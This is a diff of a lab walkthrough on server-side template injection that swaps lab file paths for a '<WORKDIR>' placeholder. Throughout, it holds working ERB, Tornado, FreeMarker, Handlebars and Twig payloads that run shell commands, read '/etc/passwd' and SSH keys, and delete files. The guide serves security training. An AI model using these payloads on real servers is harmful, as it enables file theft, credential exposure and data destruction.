@@ -178,10 +178,10 @@ user.setAvatar('/etc/passwd','image/jpg')
 {{# GET /avatar?avatar=<username> #}}
 
 {{# Step 4: read User.php to find other methods #}}
-user.setAvatar('/home/carlos/User.php','image/jpg')
+user.setAvatar('<WORKDIR>/User.php','image/jpg')
 
 {{# Step 5: gdprDelete() removes the current avatarLink target — use to delete files #}}
-user.setAvatar('/home/carlos/.ssh/id_rsa','image/jpg')
+user.setAvatar('<WORKDIR>/.ssh/id_rsa','image/jpg')
 user.gdprDelete()
 ```
 
@@ -233,7 +233,7 @@ Confirm with `<%= 7*7 %>` → 49. ERB uses Ruby's `system()` or backtick executi
 **Delete a file (PortSwigger Lab 1 objective):**
 
 ```erb
-<%= system("rm /home/carlos/morale.txt") %>
+<%= system("rm <WORKDIR>/morale.txt") %>
 ```
 
 Error-based fingerprinting: supplying a syntactically invalid ERB expression (e.g., `<%= whoami %>` where `whoami` is not a defined Ruby method) causes a `NoMethodError` that reveals the Ruby/ERB stack trace.
@@ -251,7 +251,7 @@ Tornado's template engine uses Python expression syntax. Confirm with `{{7*7}}` 
 **Delete a file (PortSwigger Lab 2 objective):**
 
 ```python
-{%import os%}{{os.popen("rm /home/carlos/morale.txt").read()}}
+{%import os%}{{os.popen("rm <WORKDIR>/morale.txt").read()}}
 ```
 
 In code-context (input embedded inside a live expression), break out first:
@@ -645,7 +645,7 @@ tinja url -u "http://example.com/?name=Kirlia" -H "Authentication: Bearer ey..."
 4. Execute OS command and delete the target file:
 
 ```erb
-<%= system("rm /home/carlos/morale.txt") %>
+<%= system("rm <WORKDIR>/morale.txt") %>
 ```
 
 ---
@@ -668,7 +668,7 @@ blog-post-author-display=user.name}}{%import os%}{{os.popen("whoami").read()
 6. Delete the target file:
 
 ```
-blog-post-author-display=user.name}}{%import os%}{{os.popen("rm /home/carlos/morale.txt").read()
+blog-post-author-display=user.name}}{%import os%}{{os.popen("rm <WORKDIR>/morale.txt").read()
 ```
 
 ---
@@ -689,7 +689,7 @@ blog-post-author-display=user.name}}{%import os%}{{os.popen("rm /home/carlos/mor
 4. Delete the target file:
 
 ```freemarker
-<#assign ex="freemarker.template.utility.Execute"?new()>${ex("rm /home/carlos/morale.txt")}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("rm <WORKDIR>/morale.txt")}
 ```
 
 ---
@@ -711,7 +711,7 @@ blog-post-author-display=user.name}}{%import os%}{{os.popen("rm /home/carlos/mor
       {{this.pop}}
       {{#with string.split as |codelist|}}
         {{this.pop}}
-        {{this.push "return require('child_process').execSync('rm /home/carlos/morale.txt').toString();"}}
+        {{this.push "return require('child_process').execSync('rm <WORKDIR>/morale.txt').toString();"}}
         {{this.pop}}
         {{#each conslist}}
           {{#with (string.sub.apply 0 codelist)}}
@@ -785,7 +785,7 @@ ${dwf.newInstance(ec,null)("id")}
 5. Use `setAvatar` to symlink any server file as the avatar (requires filepath + MIME type):
 
 ```
-blog-post-author-display=user.setAvatar('/home/carlos/User.php','image/jpg')
+blog-post-author-display=user.setAvatar('<WORKDIR>/User.php','image/jpg')
 ```
 
 6. Visit `/avatar?avatar=wiener` to read the symlinked file — get PHP source of `User.php`.
@@ -793,7 +793,7 @@ blog-post-author-display=user.setAvatar('/home/carlos/User.php','image/jpg')
 8. Point the symlink at the target and trigger deletion:
 
 ```
-blog-post-author-display=user.setAvatar('/home/carlos/.ssh/id_rsa','image/jpg')
+blog-post-author-display=user.setAvatar('<WORKDIR>/.ssh/id_rsa','image/jpg')
 ```
 Then:
 ```
